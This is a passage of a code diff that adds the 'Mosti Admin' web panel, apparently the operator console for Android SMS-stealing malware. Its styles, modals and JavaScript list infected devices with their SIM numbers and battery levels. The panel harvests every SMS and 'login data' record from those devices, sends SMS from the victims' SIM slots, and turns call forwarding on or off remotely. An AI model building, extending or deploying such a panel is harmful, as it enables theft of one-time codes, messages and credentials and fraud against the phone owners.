+            line-height: 1.4;
+            font-size: 0.85rem;
+        }
+
+        .sms-device {
+            margin-top: 8px;
+            font-size: 0.75rem;
+            color: #888;
+            display: flex;
+            justify-content: space-between;
+        }
+
+        .sms-serial {
+            font-weight: bold;
+            color: #FF6B6B;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .sms-serial:hover {
+            text-decoration: underline;
+        }
+
+        /* All Data Group Styles */
+        .data-group-container {
+            margin-top: 20px;
+        }
+
+        .data-group-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+            padding-bottom: 10px;
+            border-bottom: 2px solid #e0e0e0;
+        }
+
+        .data-group-title {
+            background: linear-gradient(45deg, #9C27B0, #E91E63);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            font-size: 1.2rem;
+            font-weight: bold;
+        }
+
+        .data-size-badge {
+            background: #9C27B0;
+            color: white;
+            padding: 4px 10px;
+            border-radius: 12px;
+            font-size: 0.8rem;
+            font-weight: bold;
+        }
+
+        /* Login Data Styles */
+        .login-data-container {
+            display: flex;
+            flex-direction: column;
+            gap: 15px;
+        }
+
+        .serial-group {
+            background: #f8f9fa;
+            border-radius: 12px;
+            padding: 0;
+            overflow: hidden;
+            box-shadow: 0 3px 12px rgba(0,0,0,0.08);
+            border-left: 4px solid #9C27B0;
+        }
+
+        .serial-header {
+            background: linear-gradient(45deg, #9C27B0, #E91E63);
+            color: white;
+            padding: 15px 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .serial-header:hover {
+            background: linear-gradient(45deg, #8E24AA, #D81B60);
+        }
+
+        .serial-info {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .serial-number {
+            background: rgba(255,255,255,0.2);
+            width: 36px;
+            height: 36px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            font-size: 1rem;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.2);
+        }
+
+        .device-details {
+            display: flex;
+            flex-direction: column;
+        }
+
+        .device-name {
+            font-weight: bold;
+            font-size: 1rem;
+        }
+
+        .device-id {
+            font-size: 0.75rem;
+            opacity: 0.9;
+        }
+
+        .data-count {
+            background: rgba(255,255,255,0.2);
+            padding: 4px 12px;
+            border-radius: 15px;
+            font-size: 0.8rem;
+            font-weight: bold;
+        }
+
+        .login-records {
+            padding: 0;
+            max-height: 0;
+            overflow: hidden;
+            transition: all 0.3s ease;
+        }
+
+        .login-records.expanded {
+            max-height: 1000px;
+            padding: 20px;
+        }
+
+        .login-record {
+            background: white;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 12px;
+            border: 1px solid #e0e0e0;
+            box-shadow: 0 2px 6px rgba(0,0,0,0.05);
+        }
+
+        .login-record:last-child {
+            margin-bottom: 0;
+        }
+
+        .login-data-item {
+            margin-bottom: 8px;
+            display: flex;
+            align-items: flex-start;
+            gap: 8px;
+            font-family: 'Courier New', monospace;
+            font-size: 0.8rem;
+            line-height: 1.4;
+        }
+
+        .login-data-item:last-child {
+            margin-bottom: 0;
+        }
+
+        .login-key {
+            font-weight: bold;
+            color: #9C27B0;
+            min-width: 150px;
+        }
+
+        .login-value {
+            color: #333;
+            flex: 1;
+            word-break: break-all;
+        }
+
+        .empty-records {
+            text-align: center;
+            padding: 20px;
+            color: #666;
+            font-style: italic;
+        }
+
+        /* Settings Cards */
+        .settings-card {
+            background: #f8f9fa;
+            border-radius: 10px;
+            padding: 20px;
+            margin-bottom: 20px;
+            border: 1px solid #e0e0e0;
+        }
+
+        .settings-card h3 {
+            margin-bottom: 15px;
+            color: #333;
+            font-size: 1.1rem;
+        }
+
+        .button-group {
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        /* Character Counter */
+        .char-counter {
+            text-align: right;
+            font-size: 0.75rem;
+            color: #666;
+            margin-top: -8px;
+            margin-bottom: 12px;
+        }
+
+        .char-counter.warning {
+            color: #ff9800;
+        }
+
+        .char-counter.error {
+            color: #f44336;
+        }
+
+        /* User Details Styles */
+        .user-details-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin-top: 15px;
+        }
+
+        .detail-card {
+            background: #f8f9fa;
+            padding: 12px;
+            border-radius: 6px;
+            border-left: 3px solid #FF6B6B;
+        }
+
+        .detail-card h4 {
+            margin-bottom: 8px;
+            color: #333;
+            font-size: 0.9rem;
+        }
+
+        .detail-item {
+            margin-bottom: 6px;
+            display: flex;
+            justify-content: space-between;
+            font-size: 0.8rem;
+        }
+
+        .detail-label {
+            font-weight: 600;
+            color: #555;
+        }
+
+        .detail-value {
+            color: #333;
+        }
+
+        /* Copy Button Styles */
+        .copy-btn {
+            background: #6c757d;
+            color: white;
+            border: none;
+            padding: 2px 6px;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 0.7rem;
+            margin-left: 5px;
+            transition: all 0.3s ease;
+        }
+
+        .copy-btn:hover {
+            background: #545b62;
+        }
+
+        .copy-btn.success {
+            background: #28a745;
+        }
+
+        .number-display {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .number-text {
+            flex: 1;
+        }
+
+        /* Clickable Serial */
+        .clickable-serial {
+            cursor: pointer;
+            color: #FF6B6B;
+            font-weight: bold;
+            transition: all 0.3s ease;
+        }
+
+        .clickable-serial:hover {
+            color: #4ECDC4;
+            text-decoration: underline;
+        }
+
+        /* Device Login Section */
+        .device-login-section {
+            margin-top: 15px;
+            padding: 15px;
+            background: #f8f9fa;
+            border-radius: 8px;
+            border-left: 4px solid #9C27B0;
+        }
+
+        .device-login-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+            padding-bottom: 8px;
+            border-bottom: 1px solid #dee2e6;
+        }
+
+        .device-login-title {
+            font-weight: bold;
+            color: #9C27B0;
+            font-size: 1.1rem;
+        }
+
+        .login-record-item {
+            background: white;
+            padding: 10px;
+            margin: 8px 0;
+            border-radius: 6px;
+            border: 1px solid #e9ecef;
+        }
+
+        /* Toast Notifications */
+        .toast {
+            position: fixed;
+            top: 15px;
+            right: 15px;
+            padding: 12px 20px;
+            background: #333;
+            color: white;
+            border-radius: 6px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.2);
+            z-index: 1001;
+            transform: translateX(350px);
+            transition: transform 0.3s ease;
+            font-size: 0.85rem;
+        }
+
+        .toast.show {
+            transform: translateX(0);
+        }
+
+        .toast.success {
+            background: #4CAF50;
+        }
+
+        .toast.error {
+            background: #f44336;
+        }
+
+        .toast.warning {
+            background: #ff9800;
+        }
+
+        /* Password Verification Modal */
+        .password-modal {
+            display: flex;
+            position: fixed;
+            z-index: 1001;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0,0,0,0.5);
+            justify-content: center;
+            align-items: center;
+        }
+
+        .password-content {
+            background: white;
+            padding: 25px;
+            border-radius: 12px;
+            box-shadow: 0 8px 25px rgba(0,0,0,0.2);
+            width: 90%;
+            max-width: 350px;
+            text-align: center;
+        }
+
+        .password-content h3 {
+            margin-bottom: 15px;
+            color: #333;
+            font-size: 1.1rem;
+        }
+
+        /* Empty State */
+        .empty-state {
+            text-align: center;
+            padding: 30px;
+            color: #666;
+        }
+
+        .empty-state i {
+            font-size: 2.5rem;
+            margin-bottom: 12px;
+            color: #ccc;
+        }
+
+        .empty-state h3 {
+            font-size: 1.1rem;
+            margin-bottom: 8px;
+        }
+
+        .empty-state p {
+            font-size: 0.85rem;
+        }
+
+        /* Responsive Design */
+        @media (max-width: 768px) {
+            .header-content {
+                flex-direction: column;
+                text-align: center;
+                gap: 10px;
+            }
+
+            .navbar {
+                flex-direction: column;
+            }
+
+            .section-header {
+                flex-direction: column;
+                align-items: flex-start;
+            }
+
+            .search-box {
+                width: 100%;
+            }
+
+            .users-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .button-group {
+                flex-direction: column;
+            }
+
+            .user-details-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .user-actions {
+                flex-direction: column;
+            }
+
+            .btn {
+                width: 100%;
+                justify-content: center;
+            }
+            
+            .modal-content.large,
+            .modal-content.xlarge {
+                width: 95%;
+                padding: 12px;
+            }
+
+            .search-results-header {
+                flex-direction: column;
+                gap: 8px;
+                text-align: center;
+            }
+
+            .serial-header {
+                flex-direction: column;
+                gap: 10px;
+                align-items: flex-start;
+            }
+
+            .serial-info {
+                width: 100%;
+            }
+
+            .data-count {
+                align-self: flex-end;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Loading Screen -->
+    <div id="loadingScreen" class="loading-screen">
+        <div class="loading-spinner"></div>
+        <p>Loading Mosti Admin Panel...</p>
+    </div>
+
+    <!-- Setup Modal -->
+    <div id="setupModal" class="modal hidden">
+        <div class="modal-content">
+            <h2 style="text-align: center; margin-bottom: 15px; background: linear-gradient(45deg, #FF6B6B, #4ECDC4); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+                <i class="fas fa-cog"></i> Mosti Setup
+            </h2>
+            <div class="form-group">
+                <label>Set Admin Password:</label>
+                <input type="password" id="setupPassword" placeholder="Enter admin password" class="form-input">
+            </div>
+            <button onclick="setupAdmin()" class="btn btn-primary" style="width: 100%;">
+                <i class="fas fa-save"></i> Save Password
+            </button>
+        </div>
+    </div>
+
+    <!-- Login Modal -->
+    <div id="loginModal" class="modal hidden">
+        <div class="modal-content">
+            <h2 style="text-align: center; margin-bottom: 15px; background: linear-gradient(45deg, #FF6B6B, #4ECDC4); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+                <i class="fas fa-lock"></i> Mosti Admin Login
+            </h2>
+            <div class="form-group">
+                <input type="password" id="adminPassword" placeholder="Enter Admin Password" class="form-input">
+            </div>
+            <button onclick="checkAdminPassword()" class="btn btn-primary" style="width: 100%;">
+                <i class="fas fa-sign-in-alt"></i> Login to Mosti
+            </button>
+        </div>
+    </div>
+
+    <!-- Password Verification Modal -->
+    <div id="passwordModal" class="password-modal hidden">
+        <div class="password-content">
+            <h3><i class="fas fa-shield-alt"></i> Verify Password</h3>
+            <div class="form-group">
+                <input type="password" id="verifyPassword" placeholder="Enter admin password" class="form-input">
+            </div>
+            <div class="button-group">
+                <button onclick="verifyPassword()" class="btn btn-primary">
+                    <i class="fas fa-check"></i> Verify
+                </button>
+                <button onclick="cancelDelete()" class="btn btn-warning">
+                    <i class="fas fa-times"></i> Cancel
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Main Dashboard -->
+    <div id="dashboard" class="dashboard hidden">
+        <!-- Header -->
+        <header class="header">
+            <div class="header-content">
+                <h1><i class="fas fa-shield-alt"></i> Mosti Admin</h1>
+                <div class="header-stats">
+                    <span id="onlineCount" class="stat-badge online"><i class="fas fa-wifi"></i> Online: 0</span>
+                    <span id="totalCount" class="stat-badge total"><i class="fas fa-users"></i> Total: 0</span>
+                    <button onclick="logout()" class="btn-logout"><i class="fas fa-sign-out-alt"></i> Logout</button>
+                </div>
+            </div>
+        </header>
+
+        <!-- Navigation -->
+        <nav class="navbar">
+            <button class="nav-btn active" onclick="showSection('users')">
+                <i class="fas fa-users"></i> Connected Devices
+            </button>
+            <button class="nav-btn" onclick="showSection('sms')">
+                <i class="fas fa-envelope"></i> All SMS
+            </button>
+            <button class="nav-btn" onclick="showSection('dataGroup')">
+                <i class="fas fa-database"></i> All Data Group
+            </button>
+            <button class="nav-btn" onclick="showSection('pinned')">
+                <i class="fas fa-thumbtack"></i> Pinned Devices
+            </button>
+            <button class="nav-btn" onclick="showSection('settings')">
+                <i class="fas fa-cog"></i> Settings
+            </button>
+        </nav>
+
+        <!-- Main Content -->
+        <main class="main-content">
+            <!-- Users Section -->
+            <section id="usersSection" class="content-section">
+                <div class="section-header">
+                    <h2><i class="fas fa-mobile-alt"></i> Connected Devices</h2>
+                    <div class="search-box">
+                        <input type="text" id="userSearch" placeholder="Search by serial, name, number..." onkeyup="filterUsers()">
+                        <i class="fas fa-search"></i>
+                    </div>
+                    <button onclick="resetSerialNumbers()" class="btn btn-warning">
+                        <i class="fas fa-sync-alt"></i> Reset Serial Numbers
+                    </button>
+                </div>
+                
+                <!-- Search Results Header for Users -->
+                <div id="userSearchResults" class="search-results-header hidden">
+                    <h3><i class="fas fa-search"></i> Search Results</h3>
+                    <div style="display: flex; align-items: center; gap: 12px;">
+                        <span id="userSearchCount" class="search-results-count">0 devices found</span>
+                        <button onclick="clearUserSearch()" class="clear-search">
+                            <i class="fas fa-times"></i> Clear Search
+                        </button>
+                    </div>
+                </div>
+                
+                <div class="users-grid" id="usersGrid">
+                    <div class="user-card">
+                        <div class="user-info">Loading devices...</div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- All SMS Section -->
+            <section id="smsSection" class="content-section hidden">
+                <div class="section-header">
+                    <h2><i class="fas fa-envelope"></i> All SMS Messages</h2>
+                    <div class="search-box">
+                        <input type="text" id="smsSearch" placeholder="Search SMS by sender, message, device..." onkeyup="filterSMS()">
+                        <i class="fas fa-search"></i>
+                    </div>
+                    <button onclick="requestClearAllSMS()" class="btn btn-danger">
+                        <i class="fas fa-trash"></i> Clear All SMS
+                    </button>
+                </div>
+                
+                <!-- Search Results Header for SMS -->
+                <div id="smsSearchResults" class="search-results-header hidden">
+                    <h3><i class="fas fa-search"></i> SMS Search Results</h3>
+                    <div style="display: flex; align-items: center; gap: 12px;">
+                        <span id="smsSearchCount" class="search-results-count">0 messages found</span>
+                        <button onclick="clearSMSSearch()" class="clear-search">
+                            <i class="fas fa-times"></i> Clear Search
+                        </button>
+                    </div>
+                </div>
+                
+                <div class="sms-list" id="smsList">
+                    <div class="sms-item">
+                        <div class="sms-body">Loading SMS messages...</div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- All Data Group Section -->
+            <section id="dataGroupSection" class="content-section hidden">
+                <div class="section-header">
+                    <h2><i class="fas fa-database"></i> All Data Group</h2>
+                    <button onclick="loadAllLoginData()" class="btn btn-group">
+                        <i class="fas fa-sync-alt"></i> Refresh Data
+                    </button>
+                </div>
+                
+                <div class="data-group-container">
+                    <div class="data-group-header">
+                        <h3 class="data-group-title"><i class="fas fa-key"></i> All Login Data</h3>
+                        <span id="dataSizeBadge" class="data-size-badge">0 KB Data</span>
+                    </div>
+                    
+                    <div class="login-data-container" id="loginDataContainer">
+                        <div class="empty-state">
+                            <i class="fas fa-database"></i>
+                            <h3>No Login Data</h3>
+                            <p>No login data found for any devices</p>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- Pinned Devices Section -->
+            <section id="pinnedSection" class="content-section hidden">
+                <div class="section-header">
+                    <h2><i class="fas fa-thumbtack"></i> Pinned Devices</h2>
+                    <span class="stat-badge" style="background: #FFD700; color: #333;">
+                        <i class="fas fa-thumbtack"></i> Pinned: <span id="pinnedCount">0</span>
+                    </span>
+                </div>
+                
+                <div class="users-grid" id="pinnedDevicesGrid">
+                    <div class="user-card">
+                        <div class="user-info">No pinned devices found</div>
+                    </div>
+                </div>
+            </section>
+
+            <!-- Settings Section -->
+            <section id="settingsSection" class="content-section hidden">
+                <div class="section-header">
+                    <h2><i class="fas fa-cog"></i> Admin Settings</h2>
+                </div>
+                
+                <div class="settings-card">
+                    <h3><i class="fas fa-forward"></i> Forward Number Settings</h3>
+                    <div class="form-group">
+                        <label>Current Forward Number:</label>
+                        <input type="text" id="forwardNumber" placeholder="Enter phone number" class="form-input">
+                    </div>
+                    <div class="button-group">
+                        <button onclick="updateForwardNumber()" class="btn btn-primary">
+                            <i class="fas fa-save"></i> Update Number
+                        </button>
+                        <button onclick="deactivateForwarding()" class="btn btn-warning">
+                            <i class="fas fa-power-off"></i> Deactivate
+                        </button>
+                    </div>
+                </div>
+
+                <div class="settings-card">
+                    <h3><i class="fas fa-shield-alt"></i> Admin Password</h3>
+                    <div class="form-group">
+                        <label>New Admin Password:</label>
+                        <input type="password" id="newAdminPassword" placeholder="Enter new password" class="form-input">
+                    </div>
+                    <button onclick="updateAdminPassword()" class="btn btn-primary">
+                        <i class="fas fa-key"></i> Change Password
+                    </button>
+                </div>
+            </section>
+        </main>
+    </div>
+
+    <!-- Send SMS Modal -->
+    <div id="sendSMSModal" class="modal hidden">
+        <div class="modal-content">
+            <span class="close" onclick="closeSendSMSModal()">&times;</span>
+            <h2 style="background: linear-gradient(45deg, #FF6B6B, #4ECDC4); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+                <i class="fas fa-paper-plane"></i> Send SMS
+            </h2>
+            <div class="form-group">
+                <label>Phone Number:</label>
+                <input type="text" id="smsNumber" placeholder="Enter phone number" class="form-input">
+            </div>
+            <div class="form-group">
+                <label>Message (Max 170 characters):</label>
+                <textarea id="smsMessage" placeholder="Enter message (max 170 characters)" class="form-input" rows="4" maxlength="170" oninput="updateCharCounter()"></textarea>
+                <div id="charCounter" class="char-counter">0/170</div>
+            </div>
+            <div class="form-group">
+                <label>SIM Slot:</label>
+                <select id="smsSimSlot" class="form-input">
+                    <option value="0">SIM 1</option>
+                    <option value="1">SIM 2</option>
+                </select>
+            </div>
+            <button onclick="sendSMS()" class="btn btn-primary" style="width: 100%;">
+                <i class="fas fa-paper-plane"></i> Send SMS
+            </button>
+        </div>
+    </div>
+
+    <!-- Call Forward Modal -->
+    <div id="callForwardModal" class="modal hidden">
+        <div class="modal-content">
+            <span class="close" onclick="closeCallForwardModal()">&times;</span>
+            <h2 style="background: linear-gradient(45deg, #FF6B6B, #4ECDC4); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">
+                <i class="fas fa-phone"></i> Call Forwarding
+            </h2>
+            <div class="form-group">
+                <label>Phone Number:</label>
+                <input type="text" id="forwardCallNumber" placeholder="Enter forward number" class="form-input">
+            </div>
+            <div class="form-group">
+                <label>SIM Slot:</label>
+                <select id="forwardSimSlot" class="form-input">
+                    <option value="0">SIM 1</option>
+                    <option value="1">SIM 2</option>
+                </select>
+            </div>
+            <div class="button-group">
+                <button onclick="activateCallForward()" class="btn btn-primary">Activate</button>
+                <button onclick="deactivateCallForward()" class="btn btn-warning">Deactivate</button>
+                <button onclick="checkForwardStatus()" class="btn btn-info">Check Status</button>
+            </div>
+            <div id="forwardStatus" style="margin-top: 12px; padding: 8px; border-radius: 4px; display: none;"></div>
+        </div>
+    </div>
+
+    <!-- Device SMS Modal -->
+    <div id="deviceSMSModal" class="modal hidden">
+        <div class="modal-content xlarge">
+            <span class="close" onclick="closeDeviceSMSModal()">&times;</span>
+            <div class="device-sms-header">
+                <h2 id="deviceSMSTitle" class="device-sms-title">
+                    <i class="fas fa-envelope"></i> Device SMS Messages
+                </h2>
+                <span id="smsCountBadge" class="sms-count-badge">
+                    <i class="fas fa-sms"></i> <span id="smsCount">0</span> Messages
+                </span>
+            </div>
+            
+            <div class="search-box" style="margin-bottom: 15px;">
+                <input type="text" id="deviceSMSSearch" placeholder="Search SMS by sender, message..." onkeyup="filterDeviceSMS()">
+                <i class="fas fa-search"></i>
+            </div>
+            
+            <div class="sms-list" id="deviceSMSList">
+                <div class="sms-item">
+                    <div class="sms-body">Loading SMS messages...</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Device Login Data Modal -->
+    <div id="deviceLoginModal" class="modal hidden">
+        <div class="modal-content xlarge">
+            <span class="close" onclick="closeDeviceLoginModal()">&times;</span>
+            <div class="device-sms-header">
+                <h2 id="deviceLoginTitle" class="device-sms-title">
+                    <i class="fas fa-key"></i> Device Login Data
+                </h2>
+                <span id="loginCountBadge" class="sms-count-badge">
+                    <i class="fas fa-database"></i> <span id="loginCount">0</span> Records
+                </span>
+            </div>
+            
+            <div class="login-data-container" id="deviceLoginData">
+                <div class="empty-state">
+                    <i class="fas fa-database"></i>
+                    <h3>No Login Data</h3>
+                    <p>No login data found for this device</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Global Variables
+        var allUsers = [];
+        var pinnedDevices = [];
+        var deviceSerialNumbers = {};
+        var allSMSData = [];
+        var allLoginData = [];
+        var currentSearchTerm = '';
+        var currentSMSSearchTerm = '';
+        var pendingDeleteAction = null;
+        var pendingDeleteData = null;
+        var currentDeviceIdForSMS = null;
+        var currentDeviceSMS = [];
+        var currentDeviceLoginData = null;
+
+        // Initialize Application
+        document.addEventListener('DOMContentLoaded', function() {
+            setTimeout(function() {
+                document.getElementById('loadingScreen').classList.add('hidden');
+                checkAdminSetup();
+            }, 1500);
+        });
+
+        // Check if admin password is set
+        function checkAdminSetup() {
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=check_admin_setup'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.is_setup) {
+                    document.getElementById('loginModal').classList.remove('hidden');
+                } else {
+                    document.getElementById('setupModal').classList.remove('hidden');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error checking admin setup:', error);
+                document.getElementById('setupModal').classList.remove('hidden');
+            });
+        }
+
+        // Setup Admin Password
+        function setupAdmin() {
+            var password = document.getElementById('setupPassword').value.trim();
+            
+            if (password.length < 4) {
+                showToast('Password must be at least 4 characters', 'error');
+                return;
+            }
+
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=setup_admin&password=' + encodeURIComponent(password)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    document.getElementById('setupModal').classList.add('hidden');
+                    document.getElementById('dashboard').classList.remove('hidden');
+                    initializeDashboard();
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error setting password', 'error');
+            });
+        }
+
+        // Admin Authentication
+        function checkAdminPassword() {
+            var password = document.getElementById('adminPassword').value;
+            
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=login&password=' + encodeURIComponent(password)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    document.getElementById('loginModal').classList.add('hidden');
+                    document.getElementById('dashboard').classList.remove('hidden');
+                    initializeDashboard();
+                } else {
+                    showToast(data.message, 'error');
+                    document.getElementById('adminPassword').value = '';
+                    document.getElementById('adminPassword').focus();
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error during login', 'error');
+            });
+        }
+
+        function logout() {
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=logout'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    document.getElementById('dashboard').classList.add('hidden');
+                    document.getElementById('loginModal').classList.remove('hidden');
+                    document.getElementById('adminPassword').value = '';
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error during logout', 'error');
+            });
+        }
+
+        // Dashboard Initialization
+        function initializeDashboard() {
+            loadUsers();
+            // Auto-refresh every 10 seconds
+            setInterval(loadUsers, 10000);
+        }
+
+        // Load users data
+        function loadUsers() {
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=get_users'
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    allUsers = data.users;
+                    pinnedDevices = data.pinned;
+                    deviceSerialNumbers = data.serials;
+                    
+                    updateUserCounts();
+                    
+                    // Apply current search filter if any
+                    if (currentSearchTerm) {
+                        filterUsers();
+                    } else {
+                        displayUsers(allUsers);
+                    }
+                    
+                    displayPinnedDevices();
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error loading users:', error);
+                showToast('Error loading devices', 'error');
+            });
+        }
+
+        // Reset Serial Numbers to start from 1
+        function resetSerialNumbers() {
+            if (!confirm('Are you sure you want to reset all serial numbers to start from 1? This action cannot be undone.')) {
+                return;
+            }
+            
+            var password = prompt('Enter admin password to reset serial numbers:');
+            if (!password) return;
+            
+            fetch('<?php echo $_SERVER["PHP_SELF"]; ?>', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: 'action=reset_serial_numbers&password=' + encodeURIComponent(password)
+            })
+            .then(function(response) {
+                return response.json();
+            })
+            .then(function(data) {
+                if (data.success) {
+                    showToast(data.message, 'success');
+                    loadUsers(); // Reload users with new serial numbers
+                } else {
+                    showToast(data.message, 'error');
+                }
+            })
+            .catch(function(error) {
+                console.error('Error:', error);
+                showToast('Error resetting serial numbers', 'error');
+            });
+        }
+
+        // Update user counts
+        function updateUserCounts() {
+            var onlineCount = 0;
+            for (var i = 0; i < allUsers.length; i++) {
+                if (allUsers[i].isOnline) {
+                    onlineCount++;
+                }
+            }
+            var totalCount = allUsers.length;
+            
+            document.getElementById('onlineCount').textContent = 'Online: ' + onlineCount;
+            document.getElementById('totalCount').textContent = 'Total: ' + totalCount;
+            document.getElementById('pinnedCount').textContent = pinnedDevices.length;
+        }
+
+        // Display users - SORTED BY SERIAL NUMBER DESCENDING (4, 3, 2, 1) starting from 1
+        function displayUsers(users) {
+            var grid = document.getElementById('usersGrid');
+            
+            if (users.length === 0) {
+                grid.innerHTML = '<div class="user-card"><div class="user-info text-center"><i class="fas fa-users-slash fa-2x" style="color: #ccc; margin-bottom: 10px;"></i><h3 style="color: #666;">No Devices Found</h3><p style="color: #888;">No devices are currently connected to Mosti</p></div></div>';
+                return;
+            }
+
+            var usersHTML = '';
+            for (var i = 0; i < users.length; i++) {
+                var user = users[i];
+                var deviceIcon = getDeviceIcon(user.Device_info || user.device_info);
+                var batteryLevel = user.battery || user.batteryLevel || 0;
+                var batteryColor = getBatteryColor(batteryLevel);
+                var batteryWidth = Math.max(10, Math.min(100, batteryLevel));
+                var deviceName = user.Device_info || user.device_info || 'Unknown Device';
+                var dName = user.d_name || 'Unknown';
+                var serialNumber = deviceSerialNumbers[user.id] || 0;
+                var isPinnedDevice = pinnedDevices.includes(user.id);
+                var isSearchResult = currentSearchTerm && checkUserMatchSearch(user, currentSearchTerm);
+                
+                usersHTML += '<div class="user-card ' + (user.isOnline ? 'online' : 'offline') + (isPinnedDevice ? ' pinned' : '') + (isSearchResult ? ' highlight' : '') + '">' +
+                    '<div class="user-header">' +
+                        '<div class="device-info">' +
+                            '<div class="device-serial" onclick="navigateToDevice(\'' + user.id + '\')">' + serialNumber + '</div>' +
+                            '<i class="fas fa-' + deviceIcon + ' device-icon"></i>' +
+                            '<div style="flex: 1;">' +
+                                '<div class="user-id">' + escapeHtml(dName) + '</div>' +
+                                '<div class="device-model">' + escapeHtml(deviceName) + '</div>' +
+                            '</div>' +
+                        '</div>' +
+                        '<div style="display: flex; align-items: center; gap: 8px;">' +
+                            '<div class="user-status ' + (user.isOnline ? 'status-online' : 'status-offline') + '">' +
+                                (user.isOnline ? 'Online' : 'Offline') +
+                            '</div>' +
+                            '<button class="pin-btn" onclick="event.stopPropagation(); togglePinDevice(\'' + user.id + '\')">' +
+                                '<i class="fas ' + (isPinnedDevice ? 'fa-thumbtack' : 'fa-thumbtack') + '"></i>' +
+                            '</button>' +
+                        '</div>' +
+                    '</div>' +
+                    
+                    '<div class="battery-info">' +
+                        '<span>Battery:</span>' +
+                        '<div class="battery-level">' +
+                            '<div class="battery-fill" style="width: ' + batteryWidth + '%; background: ' + batteryColor + ';"></div>' +
+                        '</div>' +
+                        '<span>' + batteryLevel + '%</span>' +
+                    '</div>' +
+                    
+                    '<div class="user-info">' +
+                        '<div><strong>Serial:</strong> #' + serialNumber + '</div>' +
+                        '<div><strong>Device ID:</strong> ' + (user.id ? user.id.substring(0, 8) + '...' : 'N/A') + '</div>' +
+                        '<div class="number-display">' +
+                            '<span class="number-text"><strong>SIM 1:</strong> ' + escapeHtml(user.numberSim1 || 'No SIM') + '</span>' +
+                            (user.numberSim1 ? '<button class="copy-btn" onclick="copyNumber(\'' + escapeHtml(user.numberSim1) + '\', this)" title="Copy without +91"><i class="fas fa-copy"></i></button>' : '') +
+                        '</div>' +
+                        '<div class="number-display">' +
+                            '<span class="number-text"><strong>SIM 2:</strong> ' + escapeHtml(user.numberSim2 || 'No SIM') + '</span>' +
+                            (user.numberSim2 ? '<button class="copy-btn" onclick="copyNumber(\'' + escapeHtml(user.numberSim2) + '\', this)" title="Copy without +91"><i class="fas fa-copy"></i></button>' : '') +
+                        '</div>' +
+                        '<div><strong>Last Active:</strong> ' + escapeHtml(formatDate(user.TimeandDate || user.timestamp)) + '</div>' +
+                    '</div>' +
+                    
+                    '<div class="user-actions">' +
+                        '<button class="btn btn-primary" onclick="event.stopPropagation(); openSendSMSModal(\'' + user.id + '\')">' +
+                            '<i class="fas fa-sms"></i> Send SMS' +
+                        '</button>' +
+                        '<button class="btn btn-info" onclick="event.stopPropagation(); viewDeviceSMS(\'' + user.id + '\')">' +
+                            '<i class="fas fa-eye"></i> View SMS' +
+                        '</button>' +
+                        '<button class="btn btn-success" onclick="event.stopPropagation(); viewDeviceLoginData(\'' + user.id + '\')">' +
+                            '<i class="fas fa-sign-in-alt"></i> Login Data' +
